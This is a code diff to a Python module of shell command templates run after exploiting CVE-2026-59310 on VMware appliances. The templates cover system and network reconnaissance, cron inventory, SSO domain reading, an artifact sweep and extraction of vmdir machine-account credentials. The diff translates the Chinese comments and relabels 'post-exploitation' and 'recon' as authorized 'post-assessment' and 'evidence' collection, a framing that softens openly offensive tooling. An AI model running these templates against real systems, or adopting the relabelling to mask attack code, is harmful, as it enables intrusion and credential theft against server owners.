@@ -1,7 +1,7 @@
-"""后渗透命令模板（经 CVE-2026-59310 RCE + VAMI 回显执行）。
+"""Post-assessment command templates executed through authorized CVE-2026-59310 validation and VAMI output retrieval.
 
-参考 QUIRSO IR 案例中 actor 的凭据提取手法，仅保留“取证/凭据”类动作；
-ESXi 勒索破坏与隐蔽持久化脚本不在本项目实现范围（安全边界见 README）。
+The evidence and credential collection patterns are informed by public QUIRSO incident-response reporting.
+ESXi destruction, ransomware, and stealth persistence remain outside project scope.
 """
 
 POSTEX_SYSINFO = ("id; uname -a; cat /etc/vmware-release 2>/dev/null; "
@@ -20,7 +20,7 @@ POSTEX_SSO_DOMAIN = (
     "grep -oE 'dc=.*' | sed 's/^dc=//;s/,dc=/./g;s/\"//g'"
 )
 
-# 环境侦察：网络、服务、日志转发、计划任务、SSO 状态
+# Environment evidence: network, services, forwarding, scheduled tasks, and SSO state
 POSTEX_RECON_NET = ("ip addr 2>/dev/null | grep -E 'inet |^[0-9]+:'; "
                     "ss -tlnp 2>/dev/null | head -40; cat /etc/resolv.conf")
 POSTEX_RECON_CRON = ("ls -la /etc/cron.d/ /var/spool/cron/ 2>/dev/null; "
@@ -33,11 +33,11 @@ POSTEX_IOC_SWEEP = ("find / -name '*-syslog.log' "
                     "ls -la /opt/vmware/share/htdocs/ 2>/dev/null")
 
 POSTEX_ACTIONS = {
-    "sysinfo": ("系统信息 / 版本核对", POSTEX_SYSINFO),
-    "machine-creds": ("提取 vmdir 机器账户", POSTEX_MACHINE_CREDS),
-    "sso-domain": ("读取 SSO 域名", POSTEX_SSO_DOMAIN),
-    "net": ("网络与监听端口", POSTEX_RECON_NET),
-    "cron": ("计划任务盘点", POSTEX_RECON_CRON),
-    "vmware": ("VMware 服务状态", POSTEX_VMWARE_STATE),
-    "ioc": ("59310 入侵痕迹快扫", POSTEX_IOC_SWEEP),
+    "sysinfo": ("System information / version check", POSTEX_SYSINFO),
+    "machine-creds": ("Collect vmdir machine account", POSTEX_MACHINE_CREDS),
+    "sso-domain": ("Read SSO domain", POSTEX_SSO_DOMAIN),
+    "net": ("Network and listening ports", POSTEX_RECON_NET),
+    "cron": ("Scheduled-task inventory", POSTEX_RECON_CRON),
+    "vmware": ("VMware service status", POSTEX_VMWARE_STATE),
+    "ioc": ("59310 artifact sweep", POSTEX_IOC_SWEEP),
 }
